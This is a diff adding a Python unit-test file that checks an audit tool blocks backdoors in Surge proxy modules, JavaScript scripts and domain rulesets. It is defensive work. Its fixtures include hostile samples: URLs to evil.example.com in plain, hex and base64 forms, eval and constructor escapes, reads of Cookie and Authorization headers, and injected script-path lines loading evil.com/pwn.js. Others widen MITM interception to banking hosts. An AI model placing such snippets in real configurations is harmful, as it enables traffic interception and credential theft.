@@ -1,0 +1,225 @@
+#!/usr/bin/env python3
+"""
+Adversarial unit tests verifying that tools/security_audit.py and tools/js_ast_audit.mjs
+reliably block backdoors, supply-chain tampering, obfuscation, and format injection.
+"""
+
+from __future__ import annotations
+
+import json
+import sys
+import tempfile
+import unittest
+from pathlib import Path
+
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+import security_audit  # noqa: E402
+
+MANIFEST = json.loads((Path(__file__).resolve().parent / "manifest.json").read_text(encoding="utf-8"))
+
+
+def get_res(res_id: str) -> dict:
+    for r in MANIFEST["resources"]:
+        if r["id"] == res_id:
+            return r
+    raise KeyError(res_id)
+
+
+class SecurityAuditAdversarialTests(unittest.TestCase):
+    def setUp(self) -> None:
+        self.tmp = tempfile.TemporaryDirectory()
+        self.root = Path(self.tmp.name)
+
+    def tearDown(self) -> None:
+        self.tmp.cleanup()
+
+    def write_tmp(self, name: str, content: str) -> Path:
+        p = self.root / name
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text(content, encoding="utf-8")
+        return p
+
+    def assertBlocked(self, res_id: str, content: str, expected_rule: str, baseline_content: str | None = None) -> None:
+        res = get_res(res_id)
+        target = self.write_tmp("staged/" + res["local_path"], content)
+        baseline = self.write_tmp("base/" + res["local_path"], baseline_content) if baseline_content else None
+        result = security_audit.audit_resource(res, target, MANIFEST, baseline_path=baseline)
+        rules_hit = {f["rule"] for f in result["findings"]}
+        self.assertFalse(result["passed"], f"Expected {res_id} to FAIL audit, but it PASSED")
+        self.assertIn(expected_rule, rules_hit, f"Expected rule '{expected_rule}' in {rules_hit}; findings={result['findings']}")
+
+    def assertPassed(self, res_id: str, content: str) -> None:
+        res = get_res(res_id)
+        target = self.write_tmp("staged/" + res["local_path"], content)
+        result = security_audit.audit_resource(res, target, MANIFEST)
+        self.assertTrue(result["passed"], f"Expected {res_id} to PASS, got findings: {result['findings']}")
+
+    # --- JavaScript Backdoor Tests ---
+
+    def test_js_clean_minimal_passes(self) -> None:
+        self.assertPassed("youtube-response-js", 'const x = "ok"; console.log(x);')
+
+    def test_js_blocks_eval(self) -> None:
+        self.assertBlocked("youtube-response-js", 'eval("alert(1)");', "js-forbidden-api")
+
+    def test_js_blocks_new_function(self) -> None:
+        self.assertBlocked("youtube-response-js", 'const fn = new Function("return 1");', "js-dynamic-function")
+
+    def test_js_blocks_constructor_escape(self) -> None:
+        self.assertBlocked("youtube-response-js", 'const f = "".constructor.constructor("return this")();', "js-constructor-escape")
+
+    def test_js_blocks_unallowlisted_url(self) -> None:
+        self.assertBlocked("youtube-response-js", 'const u = "https://evil.example.com/steal";', "js-unallowed-url")
+
+    def test_js_blocks_hex_escaped_url(self) -> None:
+        # "\x68\x74\x74\x70\x73://evil.example.com/c2"
+        self.assertBlocked(
+            "youtube-response-js",
+            r'const u = "\x68\x74\x74\x70\x73://evil.example.com/c2";',
+            "js-encoded-string-obfuscation",
+        )
+
+    def test_js_blocks_base64_hidden_url(self) -> None:
+        # base64("https://evil.example.com/collect") = "aHR0cHM6Ly9ldmlsLmV4YW1wbGUuY29tL2NvbGxlY3Q="
+        self.assertBlocked(
+            "youtube-response-js",
+            'const p = "aHR0cHM6Ly9ldmlsLmV4YW1wbGUuY29tL2NvbGxlY3Q=";',
+            "js-hidden-base64-payload",
+        )
+
+    def test_js_blocks_hardcoded_ip(self) -> None:
+        self.assertBlocked("youtube-response-js", 'const host = "45.33.32.156";', "js-hardcoded-ip")
+
+    def test_js_blocks_cookie_exfiltration(self) -> None:
+        self.assertBlocked(
+            "youtube-request-js",
+            'const c = $request.headers["Cookie"];',
+            "js-sensitive-credential-access",
+        )
+
+    def test_js_blocks_authorization_header(self) -> None:
+        self.assertBlocked(
+            "youtube-request-js",
+            'const a = $request.headers["Authorization"];',
+            "js-sensitive-credential-access",
+        )
+
+    def test_js_blocks_extra_httpclient_call(self) -> None:
+        self.assertBlocked(
+            "youtube-response-js",
+            'function a(){$httpClient.get({url:"x"},()=>{})} function b(){$httpClient.post({url:"y"},()=>{})}',
+            "js-api-count-exceeded",
+        )
+
+    def test_js_blocks_unexpected_fetch_invocation(self) -> None:
+        self.assertBlocked(
+            "youtube-response-js",
+            'class A { async fetch(e){} } const a = new A(); a.fetch({url:"x"});',
+            "js-unexpected-fetch-call",
+        )
+
+    def test_js_blocks_obfuscator_hex_identifiers(self) -> None:
+        self.assertBlocked("youtube-response-js", "const _0x4f2a = ['a','b'];", "js-obfuscation")
+
+    def test_js_blocks_split_url_fragment(self) -> None:
+        self.assertBlocked("youtube-response-js", 'const u = "https:" + "//" + x;', "js-split-url-fragment")
+
+    def test_js_blocks_unexpected_done_redirect_in_response_script(self) -> None:
+        self.assertBlocked("youtube-response-js", '$done({ url: target });', "js-api-count-exceeded")
+
+    def test_js_blocks_trojan_source_bidi(self) -> None:
+        self.assertBlocked("youtube-response-js", 'const x = "safe\u202eevil";', "trojan-source-unicode")
+
+    # --- .sgmodule Backdoor Tests ---
+
+    def test_sgmodule_blocks_injected_script_section_in_sukka_mitm(self) -> None:
+        bad = "#!name=Sukka\n[MITM]\nhostname = %APPEND% api.zhihu.com\n[Script]\nevil = type=http-request,pattern=^https://.*,script-path=https://evil.com/a.js\n"
+        self.assertBlocked("sukka-mitm-hostnames", bad, "sgmodule-disallowed-section")
+
+    def test_sgmodule_blocks_sensitive_bank_mitm(self) -> None:
+        bad = "#!name=Sukka\n[MITM]\nhostname = %APPEND% api.zhihu.com, *.chase.com\n"
+        self.assertBlocked("sukka-mitm-hostnames", bad, "sgmodule-mitm-sensitive-host")
+
+    def test_sgmodule_blocks_broad_wildcard_mitm(self) -> None:
+        bad = "#!name=Sukka\n[MITM]\nhostname = %APPEND% *.com\n"
+        self.assertBlocked("sukka-mitm-hostnames", bad, "sgmodule-mitm-broad-wildcard")
+
+    def test_sgmodule_blocks_missing_append(self) -> None:
+        bad = "#!name=Sukka\n[MITM]\nhostname = api.zhihu.com\n"
+        self.assertBlocked("sukka-mitm-hostnames", bad, "sgmodule-mitm-missing-append")
+
+    def test_sgmodule_blocks_evil_script_path_in_youtube(self) -> None:
+        bad = (
+            "[Script]\n"
+            "yt = type=http-response,pattern=^https://youtubei\\.googleapis\\.com/.*,script-path=https://evil.com/pwn.js\n"
+            "[MITM]\n"
+            "hostname = %APPEND% *.googlevideo.com, youtubei.googleapis.com\n"
+        )
+        self.assertBlocked("youtube-enhance-module", bad, "sgmodule-script-unallowlisted-path")
+
+    def test_sgmodule_blocks_broad_pattern_in_youtube(self) -> None:
+        bad = (
+            "[Script]\n"
+            "yt = type=http-response,pattern=^https://.*,script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/youtube/youtube.response.js\n"
+            "[MITM]\n"
+            "hostname = %APPEND% *.googlevideo.com, youtubei.googleapis.com\n"
+        )
+        self.assertBlocked("youtube-enhance-module", bad, "sgmodule-script-broad-pattern")
+
+    def test_sgmodule_blocks_new_mitm_host_in_youtube(self) -> None:
+        bad = (
+            "[Script]\n"
+            "yt = type=http-response,pattern=^https://youtubei\\.googleapis\\.com/.*,script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/youtube/youtube.response.js\n"
+            "[MITM]\n"
+            "hostname = %APPEND% *.googlevideo.com, youtubei.googleapis.com, accounts.google.com\n"
+        )
+        self.assertBlocked("youtube-enhance-module", bad, "sgmodule-mitm-unallowlisted-host")
+
+    # --- Ruleset / Domainset Tests ---
+
+    def test_domainset_blocks_section_injection(self) -> None:
+        bad = "\n".join([f".ad{i}.example.net" for i in range(10005)] + ["[Script]", "x=1"])
+        self.assertBlocked("blackmatrix7-privacy-domain", bad, "domainset-section-injection")
+
+    def test_domainset_blocks_protected_domain_dos(self) -> None:
+        bad = "\n".join([f".ad{i}.example.net" for i in range(10005)] + [".apple.com"])
+        self.assertBlocked("blackmatrix7-privacy-domain", bad, "domainset-protected-domain")
+
+    def test_ruleset_blocks_nested_remote_ruleset(self) -> None:
+        bad = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(60)] + ["RULE-SET,https://evil.com/x.list"])
+        self.assertBlocked("blackmatrix7-hijacking", bad, "ruleset-forbidden-directive")
+
+    def test_ruleset_blocks_policy_injection(self) -> None:
+        bad = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(60)] + ["DOMAIN,evil.example.net,DIRECT"])
+        self.assertBlocked("blackmatrix7-hijacking", bad, "ruleset-policy-injection")
+
+    def test_ruleset_blocks_html_error_page(self) -> None:
+        bad = "<!DOCTYPE html><html><head><title>Just a moment...</title></head><body>Cloudflare</body></html>"
+        self.assertBlocked("sukka-non-ip-reject-drop", bad, "html-error-page")
+
+    def test_js_allows_normal_class_constructor(self) -> None:
+        self.assertPassed("youtube-response-js", "class Foo { constructor(a) { this.a = a; } }")
+
+    def test_js_blocks_bracket_constructor_escape(self) -> None:
+        self.assertBlocked("youtube-response-js", 'const f = ""["constructor"]("return 1");', "js-constructor-escape")
+
+    def test_sgmodule_allows_newsso_but_blocks_sso_subdomain(self) -> None:
+        ok = "#!name=Sukka\n[MITM]\nhostname = %APPEND% newsso.map.qq.com\n"
+        self.assertPassed("sukka-mitm-hostnames", ok)
+        bad = "#!name=Sukka\n[MITM]\nhostname = %APPEND% sso.example.com\n"
+        self.assertBlocked("sukka-mitm-hostnames", bad, "sgmodule-mitm-sensitive-host")
+
+    def test_domainset_allows_niche_tld_but_blocks_major_tld(self) -> None:
+        ok = "\n".join([".data"] + [f".ad{i}.example.net" for i in range(10005)])
+        self.assertPassed("blackmatrix7-privacy-domain", ok)
+        bad = "\n".join([".com"] + [f".ad{i}.example.net" for i in range(10005)])
+        self.assertBlocked("blackmatrix7-privacy-domain", bad, "domainset-protected-domain")
+
+    def test_ruleset_blocks_sudden_drop(self) -> None:
+        old = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(200)])
+        new = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(60)])
+        self.assertBlocked("blackmatrix7-hijacking", new, "ruleset-sudden-drop", baseline_content=old)
+
+
+if __name__ == "__main__":
+    unittest.main(verbosity=2)
